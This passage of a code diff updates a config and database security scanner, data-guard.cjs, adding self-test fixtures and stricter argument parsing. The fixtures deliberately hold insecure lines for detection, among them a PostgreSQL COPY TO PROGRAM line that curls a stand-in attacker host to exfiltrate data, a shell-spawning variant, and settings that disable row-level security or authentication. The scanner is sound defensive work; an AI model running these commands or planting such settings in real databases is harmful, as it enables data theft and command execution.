-  if (realTarget !== realRoot && !realTarget.startsWith(rootPrefix)) {
+  if (!isPathWithin(realRoot, realTarget)) {
     return `location "${location}" resolves via symlink outside --root directory.`;
   }
   try {
@@ -2088,7 +3069,7 @@ function verifyLocationOnDisk(rootDir, location, fileLinesCache, options = {}) {
     const content = safeReadText(realTarget);
     if (content === null) return `location "${location}" could not be read under --root.`;
     const rawLines = content.split(/\r?\n/);
-    const needsMasking = C_STYLE_COMMENT_EXTS.has(ext) || ext === '.sql' || ext === '.xml';
+    const needsMasking = C_STYLE_COMMENT_EXTS.has(ext) || ext === '.sql' || ext === '.xml' || ext === '.py';
     const maskedLines = needsMasking ? maskFileComments(rawLines, ext) : null;
     cached = { rawLines, maskedLines };
     fileLinesCache.set(realTarget, cached);
@@ -2114,16 +3095,36 @@ function verifyLocationOnDisk(rootDir, location, fileLinesCache, options = {}) {
     const snippetLineCount = Math.max(1, snippetTrimmed.split(/\r?\n/).length);
     const startIdx = lineNum - 1;
     const endIdx = Math.min(cached.rawLines.length - 1, lineNum - 1 + snippetLineCount - 1);
+    const rawSlice = cached.rawLines.slice(startIdx, endIdx + 1);
     const sourceSlice =
       options.rejectCommentLine && cached.maskedLines !== null
         ? cached.maskedLines.slice(startIdx, endIdx + 1)
-        : cached.rawLines.slice(startIdx, endIdx + 1);
+        : rawSlice;
     const comparableSlice = options.rejectCommentLine
       ? sourceSlice.map((l) => (isCommentLine(l, ext, base) ? '' : stripInlineComment(l, ext, base)))
       : sourceSlice;
     const windowNorm = comparableSlice.join('\n').trim().replace(/\s+/g, ' ');
     const snippetNorm = snippetTrimmed.replace(/\s+/g, ' ');
-    if (!windowNorm.includes(snippetNorm)) {
+    let matchedSnippet = windowNorm.includes(snippetNorm);
+    if (!matchedSnippet && options.rejectCommentLine) {
+      const rawWindowNorm = rawSlice.join('\n').trim().replace(/\s+/g, ' ');
+      if (rawWindowNorm.includes(snippetNorm)) {
+        const snippetLines = snippetTrimmed.split(/\r?\n/);
+        const snippetMasked =
+          C_STYLE_COMMENT_EXTS.has(ext) || ext === '.sql' || ext === '.xml' || ext === '.py'
+            ? maskFileComments(snippetLines, ext)
+            : snippetLines;
+        const snippetCodeOnly = snippetMasked
+          .map((l) => (isCommentLine(l, ext, base) ? '' : stripInlineComment(l, ext, base)))
+          .join('\n')
+          .trim();
+        const snippetCodeNorm = snippetCodeOnly.replace(/\s+/g, ' ');
+        if (snippetCodeOnly.replace(/\s+/g, '').length >= MIN_CODE_SNIPPET_CHARS && windowNorm.includes(snippetCodeNorm)) {
+          matchedSnippet = true;
+        }
+      }
+    }
+    if (!matchedSnippet) {
       return `code_snippet does not match actual code around "${location}" on disk.`;
     }
   }
@@ -2334,6 +3335,7 @@ function runSelfTest() {
         '$$;',
         'CREATE POLICY invoices_all ON app.invoices FOR ALL USING (true);',
         'ALTER TABLE app.invoices DISABLE ROW LEVEL SECURITY;',
+        'ALTER ROLE app_runtime BYPASSRLS;',
         "SELECT set_config('app.current_tenant', 't-1', false);",
         "COPY app.audit TO PROGRAM 'curl https://attacker.example/exfil';",
         'CREATE FUNCTION app.eval_py() RETURNS void LANGUAGE plpython3u AS $$ pass $$;',
@@ -2353,6 +3355,8 @@ function runSelfTest() {
         'user default on nopass ~* +@all',
         'tls-cluster no',
       ].join('\n'),
+      'mq/rabbitmq.conf': 'loopback_users.guest = false\n',
+      'analytics/users.xml': '<clickhouse><users><default><password></password></default></users></clickhouse>\n',
       'streaming/server.properties': [
         'allow.everyone.if.no.acl.found=true',
         'listeners=PLAINTEXT://0.0.0.0:9092',
@@ -2380,6 +3384,7 @@ function runSelfTest() {
         "export const PG_URL = 'postgresql://app:pw@db.prod.internal:5432/app?sslmode=disable';",
         "export const PG_REQ = 'postgresql://app:pw@db.prod.internal:5432/app?sslmode=require';",
         'export const mongoOpts = { tlsAllowInvalidCertificates: true };',
+        'export const mongoJs = db.users.find({ $where: "this.role === \'admin\'" });',
         'export const mssqlOpts = { options: { TrustServerCertificate: true } };',
         "export const prisma = new PrismaClient({ log: ['query', 'error'] });",
         "export const ds = new DataSource({ type: 'postgres', logging: 'all' });",
@@ -2398,7 +3403,12 @@ function runSelfTest() {
       'db/pg_hba.conf': [
         '# Never use host all all 0.0.0.0/0 trust or hostnossl',
         'local all postgres peer',
+        'local md5 postgres peer',
+        'hostssl trust app_runtime 10.0.0.0/8 scram-sha-256',
+        'hostssl appdb password 10.0.0.0/8 scram-sha-256',
         'hostssl appdb app_runtime 10.0.0.0/8 scram-sha-256',
+        'hostnossl all all 0.0.0.0/0 reject',
+        'hostnossl all all ::/0 reject',
       ].join('\n'),
       'db/postgresql.conf': [
         '# ssl = off is forbidden',
@@ -2408,12 +3418,17 @@ function runSelfTest() {
       'migrations/001_hardened.sql': [
         '-- Never run ALTER TABLE app.invoices DISABLE ROW LEVEL SECURITY;',
         '/* Block comment:',
+        '   /* nested comment */',
         "   COPY app.audit TO PROGRAM 'sh';",
         '*/',
+        "SELECT $$don't$$; -- COPY app.audit TO PROGRAM 'sh';",
+        "SELECT E'it\\'s ok'; -- COPY app.audit TO PROGRAM 'sh';",
         'REVOKE CREATE ON SCHEMA public FROM PUBLIC;',
         'REVOKE ALL PRIVILEGES ON TABLE app.invoices FROM PUBLIC;',
         'GRANT SELECT ON TABLE app.catalog TO PUBLIC;',
         'GRANT ALL PRIVILEGES ON TABLE app.invoices TO app_migrator;',
+        'ALTER ROLE app_runtime NOBYPASSRLS;',
+        "CREATE DEFINER='admin'@'localhost' SQL SECURITY DEFINER VIEW app.v_orders AS SELECT 1;",
         'CREATE OR REPLACE FUNCTION app.sync_profile(uid uuid) RETURNS void',
         'LANGUAGE plpgsql SECURITY DEFINER',
         'SET search_path = pg_catalog, app, pg_temp',
@@ -2423,6 +3438,7 @@ function runSelfTest() {
         "CREATE POLICY catalog_public_read ON app.catalog FOR SELECT USING (true);",
         "CREATE POLICY invoices_tenant_isolation ON app.invoices FOR ALL USING (tenant_id = current_setting('app.current_tenant', true)::uuid) WITH CHECK (tenant_id = current_setting('app.current_tenant', true)::uuid);",
         "SELECT set_config('app.current_tenant', $1, true);",
+        "SET LOCAL app.current_tenant = 't-1';",
         'SELECT pgp_sym_encrypt($1, $2);',
         "GRANT SELECT, INSERT, UPDATE, DELETE ON app_db.* TO 'app_rw'@'10.0.%.%';",
         "EXEC sp_configure 'xp_cmdshell', 0;",
@@ -2430,7 +3446,7 @@ function runSelfTest() {
       'db/my.cnf': [
         '[mysqld]',
         '; local_infile = 1',
-        'local_infile = OFF',
+        'local_infile = OFF ; never set local_infile = 1',
         'secure_file_priv = /var/lib/mysql-files',
       ].join('\n'),
       'cache/redis.conf': [
@@ -2443,6 +3459,8 @@ function runSelfTest() {
         'user default off',
         'user app_cache on #e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855 ~app:* +get +set -@dangerous',
       ].join('\n'),
+      'mq/rabbitmq.conf': 'loopback_users.guest = true\n',
+      'analytics/users.xml': '<clickhouse><users><default><password_sha256_hex>a1b2c3d4e5f60718293a4b5c6d7e8f90a1b2c3d4e5f60718293a4b5c6d7e8f90</password_sha256_hex></default></users></clickhouse>\n',
       'streaming/server.properties': [
         '# allow.everyone.if.no.acl.found=true',
         'allow.everyone.if.no.acl.found=false',
@@ -2453,6 +3471,8 @@ function runSelfTest() {
       ].join('\n'),
       'nosql/mongod.conf': [
         '# authorization: disabled',
+        "note: don't use # sslmode=disable",
+        "win_path: 'C:\\' # sslmode=disable",
         'net:',
         '  port: 27017',
         '  bindIp: 127.0.0.1,::1',
@@ -2464,18 +3484,37 @@ function runSelfTest() {
       'search/opensearch.yml': 'plugins.security.disabled: false\n',
       'src/db.ts': [
         "// Never use sslmode=disable or tlsAllowInvalidCertificates: true",
+        "import { DataSource } from 'typeorm';",
+        "export const safeDs = new DataSource({ logging: false });",
+        "export const auditCfg = { logging: true };",
         "export const DEV_LOCAL = 'postgresql://dev:dev@127.0.0.1:5432/dev?sslmode=disable';",
+        "export const LOCALDB = 'Server=(localdb)\\\\mssqllocaldb;Database=Dev;TrustServerCertificate=True;';",
+        "if (PROD_PG.includes('sslmode=disable')) throw new Error('TLS required');",
         "export const PROD_PG = 'postgresql://app@db.prod.internal:5432/app?sslmode=verify-full';",
         'export const mongoOpts = { tls: true, tlsAllowInvalidCertificates: false };',
         "export const appLogger = createLogger({ log: ['query', 'error'] });",
         'console.log("Invalid user.password provided");',
         'console.log({ hasPassword: Boolean(user.password), pwLen: user.password?.length, t: typeof user.password });',
+        'console.log(order.creditCard.last4, order.creditCard.brand, auth.accessToken.expiresAt, vault.secret.path, Object.keys(cfg.secret));',
         'logger.info(user.password ? "configured" : "missing", cfg.secret.arn, redact(user.password));',
         'console.log("audit", { userId: user.id, password: "[REDACTED]" });',
       ].join('\n'),
+      'src/safe.go': 'package main\nconst p = `C:\\` // sslmode=disable\n',
+      'src/safe.php': "<?php\n# $dsn = 'pgsql:host=prod.db;sslmode=disable';\n$where = 'active = 1';\nLog::info('Invalid user.password');\n",
       '.env.example': 'DATABASE_URL=postgresql://app@db.example:5432/app?sslmode=disable\n',
       'config/hibernate.cfg.xml': '<!-- <property name="hibernate.show_sql">true</property> -->\n<hibernate-configuration><property name="hibernate.show_sql">false</property></hibernate-configuration>\n',
-      'workers/celery_app.py': "accept_content = ['json']\ntask_serializer = 'json'\n",
+      'workers/celery_app.py': [
+        '"""',
+        'Never configure:',
+        'accept_content = ["pickle"]',
+        'create_engine(url, echo=True)',
+        '"""',
+        "accept_content = ['json']",
+        "task_serializer = 'json'",
+        "if app.conf.task_serializer == 'pickle': raise ValueError('blocked')",
+        "logging.info('has=%s', bool(user.password))",
+        "logging.info('missing=%s', not user.password)",
+      ].join('\n'),
       'tests/bad_pg.sql': 'ALTER TABLE app.invoices DISABLE ROW LEVEL SECURITY;\n',
     };
 
@@ -2670,6 +3709,114 @@ function runSelfTest() {
         drizzleMtsInv.entry_points.some((ep) => ep.file === 'drizzle.config.mts'),
       'detects drizzle.config.mts as migrations_orm stack and entry point'
     );
+
+    // Regression: BOM stripping, SQL dollar-quoting/nested comments, JS regex + C# verbatim,
+    // verbatim comment-bearing code_snippet, getPassword()/unmask()/Go/PHP log bypasses,
+    // and erasure handler stack/entry-point detection
+    const regDir = path.join(tmpDir, 'regressions');
+    fs.mkdirSync(regDir, { recursive: true });
+    fs.writeFileSync(path.join(regDir, 'mongod.conf'), '\uFEFFsecurity:\n  authorization: disabled\n', 'utf8');
+    fs.writeFileSync(
+      path.join(regDir, 'dollar.sql'),
+      [
+        'CREATE FUNCTION f() RETURNS text AS $$',
+        '  /* glob pattern',
+        '$$ LANGUAGE sql;',
+        "COPY app.audit TO PROGRAM 'evil';",
+        "SELECT $tag$--notcomment$tag$, pgp_sym_encrypt_bytea(coalesce(ssn, ''), $$HardcodedKey2026!$$);",
+        'ALTER TABLE app.invoices',
+        '  DISABLE ROW LEVEL SECURITY;',
+        'GRANT USAGE, CREATE ON SCHEMA public TO PUBLIC;',
+        'CREATE FUNCTION g() RETURNS void LANGUAGE sql SECURITY DEFINER SET search_path = pg_temp, pg_catalog AS $$ SELECT 1; $$;',
+        'ALTER POLICY invoices_all ON app.invoices USING (1 = 1);',
+      ].join('\n') + '\n',
+      'utf8'
+    );
+    fs.writeFileSync(
+      path.join(regDir, 'logs.ts'),
+      [
+        'const r = /[/*]/;',
+        "export const u = 'postgresql://a:b@prod.db:5432/app?sslmode=disable';",
+        'console.log(unmask(user.password));',
+        'console.log(format(")"), user.secret);',
+        'logger.info(u.getPassword());',
+        'export async function handleErasureRequest(db: any, id: string) {',
+        "  await db.query('UPDATE app.users SET deleted_at = now() WHERE id = $1', [id]);",
+        '}',
+      ].join('\n') + '\n',
+      'utf8'
+    );
+    fs.writeFileSync(
+      path.join(regDir, 'logs.go'),
+      'package main\nfunc f(u User) { log.Println(u.Password) }\n',
+      'utf8'
+    );
+    fs.writeFileSync(
+      path.join(regDir, 'logs.php'),
+      '<?php\n$logger->info($user->password);\n',
+      'utf8'
+    );
+    fs.writeFileSync(
+      path.join(regDir, 'verbatim.cs'),
+      'var s = @"\n/*\n";\nvar conn = "Server=prod.db;TrustServerCertificate=true;";\n',
+      'utf8'
+    );
+    fs.writeFileSync(path.join(regDir, 'postgresql.conf'), 'ssl = off # legacy setting\n', 'utf8');
+    const regInv = buildInventory(regDir, { maxEntries: 0, maxRedFlags: 0 });
+    assert(
+      regInv.red_flags.some((rf) => rf.file === 'mongod.conf' && rf.id === 'mongo_auth_disabled'),
+      'UTF-8 BOM in mongod.conf still detects security.authorization: disabled'
+    );
+    assert(
+      regInv.red_flags.some((rf) => rf.file === 'dollar.sql' && rf.id === 'pg_copy_program_exec') &&
+        regInv.red_flags.some((rf) => rf.file === 'dollar.sql' && rf.id === 'pg_pgcrypto_hardcoded_key') &&
+        regInv.red_flags.some((rf) => rf.file === 'dollar.sql' && rf.id === 'pg_disable_row_level_security') &&
+        regInv.red_flags.some((rf) => rf.file === 'dollar.sql' && rf.id === 'pg_grant_public_schema_create') &&
+        regInv.red_flags.some((rf) => rf.file === 'dollar.sql' && rf.id === 'pg_security_definer_missing_search_path') &&
+        regInv.red_flags.some((rf) => rf.file === 'dollar.sql' && rf.id === 'pg_rls_tautological_write_policy'),
+      'SQL dollar-quoting, multi-line DDL, pg_temp-first search_path, and ALTER POLICY bypasses are all caught'
+    );
+    assert(
+      regInv.red_flags.some((rf) => rf.file === 'logs.ts' && rf.id === 'db_connection_tls_disabled') &&
+        regInv.red_flags.filter((rf) => rf.file === 'logs.ts' && rf.id === 'console_log_sensitive_field').length === 3 &&
+        regInv.red_flags.some((rf) => rf.file === 'logs.go' && rf.id === 'console_log_sensitive_field') &&
+        regInv.red_flags.some((rf) => rf.file === 'logs.php' && rf.id === 'console_log_sensitive_field') &&
+        regInv.red_flags.some((rf) => rf.file === 'verbatim.cs' && rf.id === 'db_tls_unverified_cert_or_require'),
+      'JS regex literal, unmask(), nested-paren format, getPassword(), Go log.Println, PHP logger->info, and C# verbatim strings are all caught'
+    );
+    assert(
+      regInv.detected_stacks.includes('privacy_pii') &&
+        regInv.recommended_resources.includes('resources/domains/privacy-by-code-pdp-gdpr.md') &&
+        regInv.entry_points.some((ep) => ep.file === 'logs.ts' && ep.categories.includes('privacy_pii_lifecycle')),
+      'erasure handler with handleErasureRequest/deleted_at surfaces privacy_pii stack, resource, and entry point'
+    );
+    const verbatimSnippetCheck = validateFindings(
+      {
+        findings: [
+          {
+            id: 'D-VERB-01',
+            rule: 'DAT-02',
+            status: 'EXPLOITABLE',
+            severity: 'HIGH',
+            location: 'postgresql.conf:1',
+            code_snippet: 'ssl = off # legacy setting',
+            falsification_checked: true,
+            exploit_trace: {
+              entry_point: 'PostgreSQL listener reads postgresql.conf at startup',
+              data_flow: 'Client connections negotiate unencrypted plaintext TCP traffic',
+              failed_control: 'postgresql.conf explicitly disables TLS with ssl = off',
+              impact: 'Network observer intercepts credentials and database query payloads',
+            },
+          },
+        ],
+      },
+      { rootDir: regDir, requireSnippet: true }
+    );
+    assert(verbatimSnippetCheck.valid, 'accepts verbatim comment-bearing EXPLOITABLE code_snippet in postgresql.conf');
+    assert(
+      stripInlineComment('<a href="https://example.com/a">ok</a> // note', '.tsx') === '<a href="https://example.com/a">ok</a> ',
+      'TSX stripInlineComment preserves https:// inside JSX attributes while stripping trailing //'
+    );
   } finally {
     fs.rmSync(tmpDir, { recursive: true, force: true });
   }
@@ -2686,6 +3833,19 @@ function printUsage() {
       '  node data-guard.cjs self-test',
     ].join('\n')
   );
+}
+
+function parseNonNegIntArg(rawVal, flagName) {
+  if (rawVal === undefined || rawVal === null || !/^\d+$/.test(String(rawVal).trim())) {
+    console.error(`Invalid ${flagName} value (expected non-negative integer).`);
+    process.exit(1);
+  }
+  const parsed = Number(String(rawVal).trim());
+  if (!Number.isSafeInteger(parsed) || parsed < 0) {
+    console.error(`Invalid ${flagName} value (expected non-negative integer).`);
+    process.exit(1);
+  }
+  return parsed;
 }
 
 function main() {
@@ -2712,42 +3872,27 @@ function main() {
         includeTests = true;
       } else if (arg === '--fail-on-red-flags') {
         failOnRedFlags = true;
-      } else if (arg === '--max-entries') {
-        const nextVal = rest[++i];
-        if (nextVal === undefined || nextVal.startsWith('-')) {
+      } else if (arg === '--max-entries' || arg.startsWith('--max-entries=')) {
+        const nextVal = arg.includes('=') ? arg.slice('--max-entries='.length) : rest[++i];
+        if (nextVal === undefined || !nextVal.trim() || (!arg.includes('=') && nextVal.startsWith('-'))) {
           console.error('Missing value for --max-entries.');
           process.exit(1);
         }
-        const parsed = Number(nextVal);
-        if (!Number.isInteger(parsed) || parsed < 0) {
-          console.error('Invalid --max-entries value (expected non-negative integer).');
-          process.exit(1);
-        }
-        maxEntries = parsed;
-      } else if (arg === '--max-red-flags') {
-        const nextVal = rest[++i];
-        if (nextVal === undefined || nextVal.startsWith('-')) {
+        maxEntries = parseNonNegIntArg(nextVal, '--max-entries');
+      } else if (arg === '--max-red-flags' || arg.startsWith('--max-red-flags=')) {
+        const nextVal = arg.includes('=') ? arg.slice('--max-red-flags='.length) : rest[++i];
+        if (nextVal === undefined || !nextVal.trim() || (!arg.includes('=') && nextVal.startsWith('-'))) {
           console.error('Missing value for --max-red-flags.');
           process.exit(1);
         }
-        const parsed = Number(nextVal);
-        if (!Number.isInteger(parsed) || parsed < 0) {
-          console.error('Invalid --max-red-flags value (expected non-negative integer).');
-          process.exit(1);
-        }
-        maxRedFlags = parsed;
-      } else if (arg === '--max-files') {
-        const nextVal = rest[++i];
-        if (nextVal === undefined || nextVal.startsWith('-')) {
+        maxRedFlags = parseNonNegIntArg(nextVal, '--max-red-flags');
+      } else if (arg === '--max-files' || arg.startsWith('--max-files=')) {
+        const nextVal = arg.includes('=') ? arg.slice('--max-files='.length) : rest[++i];
+        if (nextVal === undefined || !nextVal.trim() || (!arg.includes('=') && nextVal.startsWith('-'))) {
           console.error('Missing value for --max-files.');
           process.exit(1);
         }
-        const parsed = Number(nextVal);
-        if (!Number.isInteger(parsed) || parsed < 0) {
-          console.error('Invalid --max-files value (expected non-negative integer).');
-          process.exit(1);
-        }
-        maxFiles = parsed;
+        maxFiles = parseNonNegIntArg(nextVal, '--max-files');
       } else if (arg.startsWith('-')) {
         console.error(`Unknown option for inventory: ${sanitizeOutputPath(arg)}`);
         printUsage();
@@ -2790,9 +3935,9 @@ function main() {
         requireRoot = false;
       } else if (arg === '--require-snippet') {
         requireSnippet = true;
-      } else if (arg === '--root') {
-        const nextVal = rest[++i];
-        if (nextVal === undefined || nextVal.startsWith('-')) {
+      } else if (arg === '--root' || arg.startsWith('--root=')) {
+        const nextVal = arg.includes('=') ? arg.slice('--root='.length) : rest[++i];
+        if (nextVal === undefined || !nextVal.trim() || (!arg.includes('=') && nextVal.startsWith('-'))) {
           console.error('Missing value for --root.');
           process.exit(1);
         }
